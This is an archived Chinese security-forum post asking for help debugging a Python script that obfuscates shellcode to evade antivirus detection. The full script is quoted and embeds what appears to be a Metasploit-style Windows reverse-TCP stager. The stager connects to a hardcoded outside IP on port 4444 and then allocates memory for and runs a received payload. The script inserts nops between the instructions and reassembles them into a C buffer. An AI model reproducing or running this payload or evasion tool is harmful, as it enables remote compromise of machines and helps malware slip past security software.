@@ -1,0 +1,194 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>请教一个关于加密shellcode的py脚本</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>请教一个关于加密shellcode的py脚本</h1>
+
+<div class="meta">
+
+作者：Azjj98
+
+<br>
+
+发布时间：2020-08-14 19:24:31
+
+<br>
+
+浏览：4834
+
+&nbsp;&nbsp;
+
+评论：4
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">请教一个关于加密shellcode的py脚本</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-08-14 19:24:31</span>
+<span class="meta_comments"><a href="articles-57467.html#comments">4</a></span>
+                        <span class="meta_author"><a href="members-profile-13611.html" title="Azjj98" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Azjj98</a></span>
+                        <span class="meta_eyes">4834</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">我想问一下，为什么用原作者带的shellcode执行就不会报错，但是我自己用msf或者c2生成的shellcode就会报 <br>
+问了一个python大佬，他说代码没问题，问题出现在数据。<br>
+因为之前看免杀的文章，经常看到这个，是哪里搞错了吗，有没有遇到过这种情况的<br>
+我看报错说的是列表索引必须是整数，而不是非类型，<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2008/2008141918e7b5584604fc203f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2008/2008141918e7b5584604fc203f.png" class="size-full visible animated" width="480px"></a></div><div id="code1"><pre><code>asmarray[revision_unique[i]]="a"+str(revision_unique[i])+": "+asmarray[revision_unique[i]]<br>
+TypeError: list indices must be integers, not NoneType</code></pre></div>我就把报错的参数打印了一下，发现里面有个数据是None，这种情况应该怎么解决呢<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2008/20081419231b33ec3a8c14df9f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2008/20081419231b33ec3a8c14df9f.png" class="size-full visible animated" width="480px"></a></div><br>
+脚本链接：<a href="https://github.com/sayhi2urmom/shellcodeseperator/blob/master/main.py" target="_blank">https://github.com/sayhi2urmom/shellcodeseperator/blob/master/main.py</a><div id="code0"><pre><code class="py">from capstone import *<br>
+from keystone import *<br>
+<br>
+def assemble(code):<br>
+&nbsp; &nbsp; &nbsp; &nbsp; try:<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; ks = Ks(KS_ARCH_X86, KS_MODE_32)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; encoding, count = ks.asm(code)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return [hex(i) for i in encoding]<br>
+&nbsp; &nbsp; &nbsp; &nbsp; except KsError as e:<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; print(e)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return -1<br>
+def byteoffset2index(offset):<br>
+&nbsp; &nbsp; &nbsp; &nbsp; temp=offset<br>
+&nbsp; &nbsp; &nbsp; &nbsp; a=0<br>
+&nbsp; &nbsp; &nbsp; &nbsp; for i in md.disasm(CODE, 0x0):<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; temp-=len(i.bytes)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; a+=1<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if temp==0:<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return a<br>
+if __name__ == "__main__":<br>
+&nbsp; &nbsp; &nbsp; &nbsp; md = Cs(CS_ARCH_X86, CS_MODE_32)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; controlflow=["jmp","jz","jnz","je","jne","call","jl","ja","loop","jecxz","jle","jge","jg","jp","jnl"]<br>
+&nbsp; &nbsp; &nbsp; &nbsp; registers=["eax","ebx","edx","ebp","esp","edi","esi"]<br>
+&nbsp; &nbsp; &nbsp; &nbsp; CODE = b"\xfc\xe8\x82\x00\x00\x00\x60\x89\xe5\x31\xc0\x64\x8b\x50\x30\x8b\x52\x0c\x8b\x52\x14\x8b\x72\x28\x0f\xb7\x4a\x26\x31\xff\xac\x3c\x61\x7c\x02\x2c\x20\xc1\xcf\x0d\x01\xc7\xe2\xf2\x52\x57\x8b\x52\x10\x8b\x4a\x3c\x8b\x4c\x11\x78\xe3\x48\x01\xd1\x51\x8b\x59\x20\x01\xd3\x8b\x49\x18\xe3\x3a\x49\x8b\x34\x8b\x01\xd6\x31\xff\xac\xc1\xcf\x0d\x01\xc7\x38\xe0\x75\xf6\x03\x7d\xf8\x3b\x7d\x24\x75\xe4\x58\x8b\x58\x24\x01\xd3\x66\x8b\x0c\x4b\x8b\x58\x1c\x01\xd3\x8b\x04\x8b\x01\xd0\x89\x44\x24\x24\x5b\x5b\x61\x59\x5a\x51\xff\xe0\x5f\x5f\x5a\x8b\x12\xeb\x8d\x5d\x68\x33\x32\x00\x00\x68\x77\x73\x32\x5f\x54\x68\x4c\x77\x26\x07\xff\xd5\xb8\x90\x01\x00\x00\x29\xc4\x54\x50\x68\x29\x80\x6b\x00\xff\xd5\x6a\x0b\x59\x50\xe2\xfd\x6a\x01\x6a\x02\x68\xea\x0f\xdf\xe0\xff\xd5\x97\x68\x02\x00\x11\x5c\x89\xe6\x6a\x10\x56\x57\x68\xc2\xdb\x37\x67\xff\xd5\x85\xc0\x75\x58\x57\x68\xb7\xe9\x38\xff\xff\xd5\x57\x68\x74\xec\x3b\xe1\xff\xd5\x57\x97\x68\x75\x6e\x4d\x61\xff\xd5\x6a\x00\x6a\x04\x56\x57\x68\x02\xd9\xc8\x5f\xff\xd5\x83\xf8\x00\x7e\x2d\x8b\x36\x6a\x40\x68\x00\x10\x00\x00\x56\x6a\x00\x68\x58\xa4\x53\xe5\xff\xd5\x93\x53\x6a\x00\x56\x53\x57\x68\x02\xd9\xc8\x5f\xff\xd5\x83\xf8\x00\x7e\x07\x01\xc3\x29\xc6\x75\xe9\xc3\xbb\xf0\xb5\xa2\x56\x6a\x00\x53\xff\xd5"<br>
+&nbsp; &nbsp; &nbsp; &nbsp; asm=";".join([i.mnemonic+" "+i.op_str for i in md.disasm(CODE, 0x0)])<br>
+&nbsp; &nbsp; &nbsp; &nbsp; asmarray=asm.split(";")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; length=len(asmarray)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; tags=[]<br>
+&nbsp; &nbsp; &nbsp; &nbsp; for i in range(0,len(asmarray)):<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; for mnemonic in controlflow:<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if (mnemonic in asmarray[i]):<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; tags.append(i)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; mask=[]<br>
+&nbsp; &nbsp; &nbsp; &nbsp; for i in range(0,len(tags)):<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; for reg in registers:<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if (reg in asmarray[tags[i]]):<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; mask.append(tags[i])<br>
+&nbsp; &nbsp; &nbsp; &nbsp; [tags.remove(i) for i in mask]<br>
+&nbsp; &nbsp; &nbsp; &nbsp; tagins=[asmarray[i]&nbsp;&nbsp;for i in tags]<br>
+&nbsp; &nbsp; &nbsp; &nbsp; revision=[]<br>
+&nbsp; &nbsp; &nbsp; &nbsp; for i in range(0,len(tagins)):<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; b=tagins[i][tagins[i].index("0x"):]<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; n=byteoffset2index(int(b,16))<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; revision.append(n)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; revision_unique=list(set(revision))<br>
+&nbsp; &nbsp; &nbsp; &nbsp; for i in range(0,len(revision_unique)):<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; asmarray[revision_unique[i]]="a"+str(revision_unique[i])+": "+asmarray[revision_unique[i]]<br>
+&nbsp; &nbsp; &nbsp; &nbsp; tagins=[asmarray[i]&nbsp;&nbsp;for i in tags]<br>
+&nbsp; &nbsp; &nbsp; &nbsp; for i in range(0,len(tags)):<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; asmarray[tags[i]]=tagins[i][:tagins[i].index("0x")]+"a"+str(revision[i])<br>
+&nbsp; &nbsp; &nbsp; &nbsp; obfuscation="nop"<br>
+&nbsp; &nbsp; &nbsp; &nbsp; code=obfuscation+";"+(";"+obfuscation+";").join(asmarray)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; print("unsigned char buf[]="+str(assemble(code)).replace("\'","").replace("[","{").replace("]","}")+";")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; print("unsigned char buf[]="+str(assemble(code)[::-1]).replace("\'","").replace("[","{").replace("]","}")+";")</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Research-articles.html">安全研究</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/36/11_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-13611.html"><span class="gif_rain" style="color: #FF0478; text-shadow: 2px 2px 5px #007CFF; font-weight: 800;">Azjj98</span></a><span class="posts">11篇文章</span><span class="posts">185篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">Az 弟弟</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
